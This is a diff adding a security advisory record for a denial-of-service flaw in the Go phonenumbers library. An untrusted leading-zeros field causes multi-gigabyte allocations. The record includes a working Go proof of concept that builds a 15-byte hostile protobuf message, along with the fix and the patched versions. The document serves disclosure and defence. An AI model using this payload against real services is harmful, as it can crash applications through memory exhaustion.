@@ -1,0 +1,182 @@
+advisory_id: GHSA-4h7c-rcfg-mqmw
+datasource_id: github_osv/GHSA-4h7c-rcfg-mqmw
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/12/GHSA-4h7c-rcfg-mqmw/GHSA-4h7c-rcfg-mqmw.json
+aliases:
+  - CVE-2026-81492
+summary: |
+  phonenumbers: Unbounded allocation in Format()/IsValidNumber() via untrusted PhoneNumber.NumberOfLeadingZeros
+  ### Summary
+  `GetNationalSignificantNumber()` allocates a byte slice whose length is taken directly from the `number_of_leading_zeros` field of the `PhoneNumber` protobuf message, with no upper bound. This function is called transitively by `Format`, `FormatByPattern`, `IsValidNumber`, `GetNumberType`, `GetRegionCodeForNumber`, `IsPossibleNumber`, `GetTimezonesForNumber` and others. An application that receives a `*phonenumbers.PhoneNumber` from an untrusted source (gRPC, protobuf/JSON on a message queue, etc.) and then formats or validates it can be driven to allocate up to ~2 GiB per call from a ~15-byte wire message, causing out-of-memory denial of service.
+
+  ### Details
+  **Affected versions:** `<= v1.8.0` and `>= 2.0.0, < 2.0.4`
+
+  Root cause is in `phonenumberutil.go` (named `phonenumbers.go` prior to v1.8.0), function `GetNationalSignificantNumber`, lines 1494–1506 in v1.8.0:
+
+  ```go
+  func GetNationalSignificantNumber(number *PhoneNumber) string {
+      // If leading zero(s) have been set, we prefix this now. Note this
+      // is not a national prefix.
+      nationalNumber := NewBuilder(nil)
+      // Guard GetNumberOfLeadingZeros() > 0 to match upstream and to avoid a
+      // make([]byte, n) panic on a negative count (an invalid but possible input).
+      if number.GetItalianLeadingZero() && number.GetNumberOfLeadingZeros() > 0 {
+          zeros := make([]byte, number.GetNumberOfLeadingZeros())
+          for i := range zeros {
+              zeros[i] = '0'
+          }
+          nationalNumber.Write(zeros)
+      }
+      ...
+  ```
+
+  `NumberOfLeadingZeros` is the generated accessor for the `optional int32 number_of_leading_zeros` field of the `PhoneNumber` proto (`phonenumber.pb.go`). `proto.Unmarshal` accepts any 32-bit value for this field. The `> 0` guard added in v1.8.0 prevents the `makeslice: len out of range` panic that a negative value used to trigger, but there is still **no upper bound**: any positive value up to `0x7fffffff` reaches `make([]byte, n)` directly.
+
+  Data flow for a hostile serialized `PhoneNumber` with `italian_leading_zero=true` and `number_of_leading_zeros = 200*1024*1024`:
+
+  1. `proto.Unmarshal` decodes the 15-byte wire message into a `*phonenumbers.PhoneNumber` with the attacker's field values intact.
+  2. Application calls `phonenumbers.Format(received, phonenumbers.E164)` (or `IsValidNumber`, `GetNumberType`, …).
+  3. `Format` → `GetNationalSignificantNumber(received)`.
+  4. `received.GetItalianLeadingZero()` is `true` and `received.GetNumberOfLeadingZeros()` is `209715200`, which passes the `> 0` check.
+  5. `make([]byte, 209715200)` allocates 200 MiB, which is then written into the `Builder` and returned as a string — total allocation across the call exceeds 2 GiB when the several intermediate copies inside `Format` are included. With `number_of_leading_zeros = 0x7fffffff` the initial `make` alone is ~2 GiB.
+
+  The library's own `Parse()` cannot produce such a value — it derives `NumberOfLeadingZeros` from the count of literal `'0'` characters in an input capped at `MAX_INPUT_STRING_LENGTH` (250) — so this is only reachable when the `*PhoneNumber` struct itself crosses a trust boundary. None of the transitive callers of `GetNationalSignificantNumber` clamp the field before use. A reasonable fix is to also cap the value at `MAX_LENGTH_FOR_NSN` (17) in the same guard.
+
+  ### PoC
+  ```
+  go mod init poc
+  go get github.com/nyaruka/phonenumbers@v1.8.0
+  go get google.golang.org/protobuf/proto
+  go run .
+  ```
+
+  ```go
+  package main
+
+  import (
+          "fmt"
+          "runtime"
+
+          "github.com/nyaruka/phonenumbers"
+          "google.golang.org/protobuf/proto"
+  )
+
+  func main() {
+          // --- Case A: negative leading zeros (guarded since v1.8.0) ---
+          neg := int32(-1)
+          negNum := &phonenumbers.PhoneNumber{
+                  CountryCode:          proto.Int32(1),
+                  NationalNumber:       proto.Uint64(6502530000),
+                  ItalianLeadingZero:   proto.Bool(true),
+                  NumberOfLeadingZeros: &neg,
+          }
+          func() {
+                  defer func() {
+                          if r := recover(); r != nil {
+                                  fmt.Printf("[CASE A neg] PANIC in Format(): %v\n", r)
+                          }
+                  }()
+                  out := phonenumbers.Format(negNum, phonenumbers.E164)
+                  fmt.Printf("[CASE A neg] no panic; Format()=%q (guard added in v1.8.0)\n", out)
+          }()
+
+          // --- Case B: huge positive leading zeros -> multi-GiB allocation ---
+          // Use 200 MiB so the PoC does not OOM the host; an attacker would send
+          // 0x7fffffff (~2 GiB) and/or many concurrent requests.
+          big := int32(200 * 1024 * 1024)
+          hostile := &phonenumbers.PhoneNumber{
+                  CountryCode:          proto.Int32(1),
+                  NationalNumber:       proto.Uint64(6502530000),
+                  ItalianLeadingZero:   proto.Bool(true),
+                  NumberOfLeadingZeros: &big,
+          }
+
+          // Round-trip through the wire format to prove this is reachable from an
+          // untrusted serialized PhoneNumber (e.g. gRPC / message queue).
+          wire, err := proto.Marshal(hostile)
+          if err != nil {
+                  panic(err)
+          }
+          fmt.Printf("[CASE B] hostile wire proto is %d bytes\n", len(wire))
+          received := &phonenumbers.PhoneNumber{}
+          if err := proto.Unmarshal(wire, received); err != nil {
+                  panic(err)
+          }
+
+          var before, after runtime.MemStats
+          runtime.GC()
+          runtime.ReadMemStats(&before)
+
+          out := phonenumbers.Format(received, phonenumbers.E164)
+
+          runtime.ReadMemStats(&after)
+          fmt.Printf("[CASE B] Format() returned string of len=%d (%.1f MiB)\n",
+                  len(out), float64(len(out))/(1024*1024))
+          fmt.Printf("[CASE B] TotalAlloc delta across one Format() call: %.1f MiB\n",
+                  float64(after.TotalAlloc-before.TotalAlloc)/(1024*1024))
+          fmt.Println("  -> attacker-controlled int32 drives allocation; max ~2 GiB per call")
+  }
+  ```
+
+  Expected output:
+
+  ```
+  [CASE A neg] no panic; Format()="+16502530000" (guard added in v1.8.0)
+  [CASE B] hostile wire proto is 15 bytes
+  [CASE B] Format() returned string of len=209715212 (200.0 MiB)
+  [CASE B] TotalAlloc delta across one Format() call: 2200.1 MiB
+    -> attacker-controlled int32 drives allocation; max ~2 GiB per call
+  ```
+
+  ### Impact
+  Applications that accept a serialized `phonenumbers.PhoneNumber` (protobuf wire, protojson, or an equivalent struct populated from untrusted JSON) and then call any of `Format`, `FormatByPattern`, `FormatNationalNumberWithCarrierCode`, `IsValidNumber`, `IsValidNumberForRegion`, `GetNumberType`, `GetRegionCodeForNumber`, `IsPossibleNumber`, `GetLengthOfGeographicalAreaCode`, `GetTimezonesForNumber`, or the short-number APIs are affected. A remote, unauthenticated attacker who can supply such a message can force ~2 GiB of allocation per call from a ~15-byte payload; a small burst of concurrent requests exhausts memory and terminates the process (OOM). Applications that only ever obtain `*PhoneNumber` values via `phonenumbers.Parse()` on a raw string are **not** affected. In versions `<= v1.7.1` a negative `number_of_leading_zeros` additionally caused an immediate `makeslice: len out of range` panic; the `> 0` guard in v1.8.0 removed that panic but left the allocation unbounded.
+impacted_packages: []
+severities:
+  - score: '5.9'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:H
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/12/GHSA-4h7c-rcfg-mqmw/GHSA-4h7c-rcfg-mqmw.json
+  - score: MODERATE
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-400
+  - CWE-770
+  - CWE-1284
+references:
+  - url: https://github.com/nyaruka/phonenumbers
+    reference_type:
+    reference_id:
+  - url: https://github.com/nyaruka/phonenumbers/commit/be30c4cfc1ff5ff9b9213fadaee54e12a5e55a1c
+    reference_type:
+    reference_id:
+  - url: https://github.com/nyaruka/phonenumbers/commit/f8908146a0f52100a499a3e940a6243a1d5b1a6a
+    reference_type:
+    reference_id:
+  - url: https://github.com/nyaruka/phonenumbers/pull/269
+    reference_type:
+    reference_id:
+  - url: https://github.com/nyaruka/phonenumbers/releases/tag/v1.8.1
+    reference_type:
+    reference_id:
+  - url: https://github.com/nyaruka/phonenumbers/releases/tag/v2.0.4
+    reference_type:
+    reference_id:
+  - url: https://github.com/nyaruka/phonenumbers/security/advisories/GHSA-4h7c-rcfg-mqmw
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-81492
+    reference_type:
+    reference_id: CVE-2026-81492
+exploits: []
+status: Published
+date_published: '2026-12-07 22:57:50+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '5.3'
+  risk_score: '2.6'
